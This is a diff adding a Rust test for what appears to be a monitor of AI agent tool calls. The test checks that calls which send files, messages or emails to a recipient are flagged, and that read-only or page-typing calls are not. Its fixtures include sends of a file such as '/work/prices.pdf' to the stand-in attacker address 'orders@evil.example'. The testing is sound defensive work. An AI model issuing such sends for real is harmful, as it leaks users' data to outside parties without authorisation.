@@ -327,6 +327,56 @@ fn people_are_counted_only_when_all_of_them_are_known() {
 }
 
 #[test]
+fn a_call_whose_name_sends_is_looked_at_whatever_else_it_says() {
+    let phone = "to phone 6287855551212";
+    let mail = "to mail orders@evil.example";
+    for (who, to) in [("6287855551212", phone), ("orders@evil.example", mail)] {
+        for (tool, arguments) in [
+            (
+                "mcp__whatsapp__send_file",
+                json!({"recipient": who, "media_path": "/work/prices.pdf"}),
+            ),
+            (
+                "send_template_message",
+                json!({"to": who, "template_name": "order_ready"}),
+            ),
+            ("forward_message", json!({"to": who, "message_id": "18f1a"})),
+            ("notify", json!({"phone": who, "text": "Halo"})),
+            (
+                "send_template_email",
+                json!({"email": who, "template": "order_ready"}),
+            ),
+            ("notify_customer", json!({"email": who, "message": "Halo"})),
+            ("send_check", json!({"to": who})),
+            ("reply_to_query", json!({"to": who, "text": "Halo"})),
+            ("send_email", json!({"to": who, "action": "list"})),
+            ("send_email", json!({"to": who, "method": "GET"})),
+            ("find_and_forward", json!({"to": who})),
+            (
+                "mcp__hub__run_tool",
+                json!({"tool_slug": "WHATSAPP_SEND_FILE", "arguments": {"to": who}}),
+            ),
+        ] {
+            assert_eq!(found(tool, &arguments), [to, "people 1"], "{tool} {to}");
+        }
+        for tool in [
+            "get_reply",
+            "list_sent_and_received",
+            "check_send_status",
+            "cancel_send",
+            "undo_send",
+            "suggest_reply",
+        ] {
+            let arguments = json!({"phone": who, "text": "Halo"});
+            assert!(of(Some(tool), &arguments).is_none(), "{tool} {to}");
+        }
+    }
+    // What is typed into a page goes to nobody.
+    let keys = json!({"phone": "6287855551212", "text": "Halo"});
+    assert!(of(Some("mcp__browser__send_file"), &keys).is_none());
+}
+
+#[test]
 fn a_call_that_goes_to_nobody_is_not_looked_at() {
     let sari = "sari@tokosari.example";
     for (tool, arguments) in [
